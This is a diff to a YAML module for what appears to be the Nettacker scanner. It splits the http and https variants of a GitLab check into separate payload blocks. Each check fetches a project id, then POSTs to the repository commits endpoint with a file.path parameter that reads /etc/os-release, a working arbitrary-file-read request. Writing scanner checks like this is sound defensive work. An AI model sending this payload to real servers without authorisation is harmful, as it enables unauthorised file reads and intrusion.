@@ -43,10 +43,8 @@ payloads:
             data:
               schema:
                 - "http"
-                - "https"
               ports:
                 - 80
-                - 443
         response:
           save_to_temp_events_only: get_project_id
           condition_type: and
@@ -74,9 +72,67 @@ payloads:
             data:
               schema:
                 - "http"
-                - "https"
               ports:
                 - 80
+        data: ""
+        response:
+          dependent_on_temp_event: get_project_id
+          condition_type: and
+          conditions:
+            status_code:
+              regex: "200"
+              reverse: false
+            content:
+              regex: "PRETTY_NAME="
+              reverse: false
+
+  - library: http
+    steps:
+      - method: get
+        timeout: 5
+        headers:
+          User-Agent: "{user_agent}"
+        allow_redirects: false
+        ssl: false
+        url:
+          nettacker_fuzzer:
+            input_format: "{{schema}}://{target}:{{ports}}/api/v4/projects?simple=true&per_page=1"
+            prefix: ""
+            suffix: ""
+            interceptors:
+            data:
+              schema:
+                - "https"
+              ports:
+                - 443
+        response:
+          save_to_temp_events_only: get_project_id
+          condition_type: and
+          conditions:
+            status_code:
+              regex: "200"
+              reverse: false
+            content:
+              regex: "\"id\":(\\d+)"
+              reverse: false
+
+      - method: post
+        timeout: 5
+        headers:
+          User-Agent: "{user_agent}"
+          Content-Type: application/x-www-form-urlencoded
+        allow_redirects: false
+        ssl: false
+        url:
+          nettacker_fuzzer:
+            input_format: "{{schema}}://{target}:{{ports}}/api/v4/projects/dependent_on_temp_event[0]['content'][0]/repository/commits.json?file=&file.size=64&Content-Type=application%2Fx-www-form-urlencoded&file.path=%2Fetc%2Fos-release"
+            prefix: ""
+            suffix: ""
+            interceptors:
+            data:
+              schema:
+                - "https"
+              ports:
                 - 443
         data: ""
         response:
